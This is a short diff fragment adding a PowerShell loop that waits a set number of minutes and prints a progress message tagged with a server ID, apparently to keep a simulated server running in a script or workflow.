+          for ($i = 1; $i -le $minutes; $i++) {
+            Start-Sleep -Seconds 60
+            Write-Host "[Server $env:SERVER_ID] Running ($i/$minutes)..."
+          }
